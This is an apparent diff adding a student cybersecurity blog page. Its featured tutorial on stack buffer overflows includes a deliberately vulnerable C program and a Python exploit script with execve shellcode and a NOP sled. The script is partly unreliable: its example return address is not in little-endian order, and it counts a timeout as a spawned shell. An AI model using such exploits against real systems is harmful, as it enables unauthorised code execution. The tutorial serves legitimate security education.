@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Blog | CyberSec Terminal</title>
+    <meta name="description" content="Cybersecurity blog posts, tutorials, and insights from a cybersecurity student.">
+    <link rel="stylesheet" href="styles.css">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@300;400;500;600&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+</head>
+<body>
+    <!-- Matrix Rain Background -->
+    <canvas id="matrix-rain"></canvas>
+    
+    <!-- Navigation -->
+    <nav class="terminal-nav">
+        <div class="nav-container">
+            <div class="logo">
+                <span class="prompt">$</span> 
+                <a href="index.html" style="color: inherit; text-decoration: none;">
+                    <span class="terminal-text">cybersec_terminal</span>
+                </a>
+                <span class="cursor">|</span>
+            </div>
+            <ul class="nav-menu">
+                <li><a href="index.html#home" class="nav-link">~/home</a></li>
+                <li><a href="index.html#about" class="nav-link">./about</a></li>
+                <li><a href="index.html#scripts" class="nav-link">./scripts</a></li>
+                <li><a href="blog.html" class="nav-link active">./blog</a></li>
+                <li><a href="index.html#youtube" class="nav-link">./youtube</a></li>
+                <li><a href="index.html#contact" class="nav-link">./contact</a></li>
+            </ul>
+            <div class="hamburger">
+                <span></span>
+                <span></span>
+                <span></span>
+            </div>
+        </div>
+    </nav>
+
+    <!-- Main Content -->
+    <main style="padding-top: 100px;">
+        <!-- Blog Header -->
+        <section class="section">
+            <div class="container">
+                <div class="section-header">
+                    <h1 class="glitch" data-text="$ cat blog.log">$ cat blog.log</h1>
+                    <p class="cyan-text">Cybersecurity insights, tutorials, and research findings</p>
+                </div>
+            </div>
+        </section>
+
+        <!-- Featured Post -->
+        <section class="section">
+            <div class="container">
+                <div class="blog-post featured-post">
+                    <div class="post-header">
+                        <span class="featured-badge">Featured</span>
+                        <h2>Complete Guide to Buffer Overflow Exploitation</h2>
+                        <div class="post-meta">
+                            <span class="author">By CyberSec Student</span>
+                            <span class="date">March 15, 2024</span>
+                            <span class="category">Exploitation</span>
+                            <span class="read-time">15 min read</span>
+                        </div>
+                    </div>
+                    <div class="post-content">
+                        <p>Buffer overflow vulnerabilities remain one of the most critical security issues in software development. In this comprehensive guide, we'll explore the fundamentals of buffer overflows, how they work, and most importantly, how to identify and exploit them in a controlled, ethical environment.</p>
+                        
+                        <h3>What is a Buffer Overflow?</h3>
+                        <p>A buffer overflow occurs when data written to a buffer exceeds its allocated memory space, causing adjacent memory locations to be overwritten. This can lead to arbitrary code execution, denial of service, or information disclosure.</p>
+                        
+                        <div class="code-block">
+                            <div class="code-header">
+                                <span>vulnerable_program.c</span>
+                                <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+                            </div>
+                            <pre><code>#include &lt;stdio.h&gt;
+#include &lt;string.h&gt;
+
+void vulnerable_function(char *input) {
+    char buffer[64];
+    strcpy(buffer, input);  // Dangerous! No bounds checking
+    printf("Input: %s\n", buffer);
+}
+
+int main(int argc, char **argv) {
+    if (argc != 2) {
+        printf("Usage: %s &lt;input&gt;\n", argv[0]);
+        return 1;
+    }
+    vulnerable_function(argv[1]);
+    return 0;
+}</code></pre>
+                        </div>
+                        
+                        <h3>Exploitation Process</h3>
+                        <ol>
+                            <li><strong>Identify the vulnerability</strong> - Use static analysis or fuzzing</li>
+                            <li><strong>Determine buffer size</strong> - Find the exact offset to overwrite return address</li>
+                            <li><strong>Control execution flow</strong> - Redirect program execution to our shellcode</li>
+                            <li><strong>Exploit mitigations</strong> - Bypass ASLR, DEP, and stack canaries</li>
+                        </ol>
+                        
+                        <h3>Python Exploit Script</h3>
+                        <div class="code-block">
+                            <div class="code-header">
+                                <span>exploit.py</span>
+                                <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+                            </div>
+                            <pre><code>#!/usr/bin/env python3
+import subprocess
+import sys
+
+def create_payload():
+    # Buffer size: 64 bytes
+    # RBP: 8 bytes  
+    # Return address: 8 bytes
+    offset = 72
+    
+    # Shellcode (execve("/bin/sh"))
+    shellcode = (
+        b"\x48\x31\xd2\x48\xbb\x2f\x2f\x62\x69\x6e\x2f\x73\x68\x48\xc1\xeb"
+        b"\x08\x53\x48\x89\xe7\x50\x57\x48\x89\xe6\xb0\x3b\x0f\x05"
+    )
+    
+    # NOP sled
+    nop_sled = b"\x90" * (offset - len(shellcode))
+    
+    # Return address (stack address)
+    ret_addr = b"\x7f\xff\xff\xff\xdc\xe0"  # Example address
+    
+    payload = nop_sled + shellcode + ret_addr
+    return payload
+
+def exploit():
+    payload = create_payload()
+    
+    try:
+        # Execute vulnerable program
+        process = subprocess.run(
+            ["./vulnerable_program", payload],
+            capture_output=True,
+            timeout=5
+        )
+        print(f"Return code: {process.returncode}")
+        print(f"Output: {process.stdout.decode()}")
+        
+    except subprocess.TimeoutExpired:
+        print("[+] Exploitation successful! Shell spawned.")
+    except Exception as e:
+        print(f"[-] Exploitation failed: {e}")
+
+if __name__ == "__main__":
+    exploit()</code></pre>
+                        </div>
+                        
+                        <div class="warning-box">
+                            <i class="fas fa-exclamation-triangle"></i>
+                            <strong>Warning:</strong> This information is for educational purposes only. Always obtain proper authorization before testing on any systems. Use only in controlled environments like your own lab setup.
+                        </div>
+                        
+                        <h3>Mitigation Techniques</h3>
+                        <ul>
+                            <li><strong>Stack Canaries:</strong> Random values placed on the stack to detect overwrites</li>
+                            <li><strong>ASLR:</strong> Address Space Layout Randomization makes addresses unpredictable</li>
+                            <li><strong>DEP/NX:</strong> Data Execution Prevention marks stack as non-executable</li>
+                            <li><strong>Safe Functions:</strong> Use strncpy(), snprintf() instead of unsafe alternatives</li>
+                        </ul>
+                        
+                        <p>Understanding buffer overflows is crucial for both offensive and defensive cybersecurity. As defenders, we need to know how these attacks work to better protect our systems. As ethical hackers, this knowledge helps us identify and report vulnerabilities responsibly.</p>
+                    </div>
+                    <div class="post-footer">
+                        <div class="tags">
+                            <span class="tag">buffer-overflow</span>
+                            <span class="tag">exploitation</span>
+                            <span class="tag">binary-exploitation</span>
+                            <span class="tag">cybersecurity</span>
+                        </div>
+                        <div class="social-share">
+                            <a href="#" class="share-btn"><i class="fab fa-twitter"></i> Tweet</a>
+                            <a href="#" class="share-btn"><i class="fab fa-linkedin"></i> Share</a>
+                            <a href="#" class="share-btn"><i class="fas fa-link"></i> Copy Link</a>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- More Posts -->
+        <section class="section">
+            <div class="container">
+                <h2 class="section-title green-text">$ ls -la more_posts/</h2>
+                <div class="blog-grid">
+                    <article class="blog-card">
+                        <div class="card-header">
+                            <h3>Web Application Penetration Testing Methodology</h3>
+                            <div class="post-meta">
+                                <span class="date">March 10, 2024</span>
+                                <span class="category">Web Security</span>
+                            </div>
+                        </div>
+                        <p>A systematic approach to testing web applications for security vulnerabilities, including OWASP Top 10 and beyond.</p>
+                        <div class="card-footer">
+                            <a href="#" class="read-more">Read Full Post →</a>
+                            <span class="read-time">12 min read</span>
+                        </div>
+                    </article>
+
+                    <article class="blog-card">
+                        <div class="card-header">
+                            <h3>Building a Cybersecurity Home Lab</h3>
+                            <div class="post-meta">
+                                <span class="date">March 5, 2024</span>
+                                <span class="category">Lab Setup</span>
+                            </div>
+                        </div>
+                        <p>Complete guide to setting up a virtual cybersecurity lab for safe learning and testing with VirtualBox and VMware.</p>
+                        <div class="card-footer">
+                            <a href="#" class="read-more">Read Full Post →</a>
+                            <span class="read-time">20 min read</span>
+                        </div>
+                    </article>
+
+                    <article class="blog-card">
+                        <div class="card-header">
+                            <h3>Network Reconnaissance with Nmap</h3>
+                            <div class="post-meta">
+                                <span class="date">February 28, 2024</span>
+                                <span class="category">Network Security</span>
+                            </div>
+                        </div>
+                        <p>Advanced Nmap techniques for network discovery, port scanning, and service enumeration in penetration testing.</p>
+                        <div class="card-footer">
+                            <a href="#" class="read-more">Read Full Post →</a>
+                            <span class="read-time">8 min read</span>
+                        </div>
+                    </article>
+
+                    <article class="blog-card">
+                        <div class="card-header">
+                            <h3>SQL Injection: From Basics to Advanced</h3>
+                            <div class="post-meta">
+                                <span class="date">February 20, 2024</span>
+                                <span class="category">Web Security</span>
+                            </div>
+                        </div>
+                        <p>Comprehensive guide covering SQL injection techniques, from basic authentication bypass to advanced blind SQL injection.</p>
+                        <div class="card-footer">
+                            <a href="#" class="read-more">Read Full Post →</a>
+                            <span class="read-time">18 min read</span>
+                        </div>
+                    </article>
+
+                    <article class="blog-card">
+                        <div class="card-header">
+                            <h3>Python for Cybersecurity Automation</h3>
+                            <div class="post-meta">
+                                <span class="date">February 15, 2024</span>
+                                <span class="category">Automation</span>
+                            </div>
+                        </div>
+                        <p>Learn how to automate cybersecurity tasks with Python, including vulnerability scanning and report generation.</p>
+                        <div class="card-footer">
+                            <a href="#" class="read-more">Read Full Post →</a>
+                            <span class="read-time">15 min read</span>
+                        </div>
+                    </article>
+
+                    <article class="blog-card">
+                        <div class="card-header">
+                            <h3>Digital Forensics: Memory Analysis</h3>
+                            <div class="post-meta">
+                                <span class="date">February 10, 2024</span>
+                                <span class="category">Digital Forensics</span>
+                            </div>
+                        </div>
+                        <p>Introduction to memory forensics using Volatility framework for incident response and malware analysis.</p>
+                        <div class="card-footer">
+                            <a href="#" class="read-more">Read Full Post →</a>
+                            <span class="read-time">22 min read</span>
+                        </div>
+                    </article>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <!-- Footer -->
+    <footer class="footer">
+        <div class="container">
+            <div class="footer-content">
+                <p>&copy; 2024 CyberSec Terminal. All rights reserved.</p>
+                <p>Made with ❤️ and lots of ☕ by a cybersecurity enthusiast</p>
+            </div>
+        </div>
+    </footer>
+
+    <script src="script.js"></script>
+    <script>
+        // Code copy functionality
+        function copyCode(button) {
+            const codeBlock = button.closest('.code-block').querySelector('code');
+            const text = codeBlock.textContent;
+            
+            navigator.clipboard.writeText(text).then(() => {
+                button.textContent = 'Copied!';
+                button.style.background = '#00ff00';
+                
+                setTimeout(() => {
+                    button.textContent = 'Copy';
+                    button.style.background = '';
+                }, 2000);
+            });
+        }
+    </script>
+</body>
+</html>
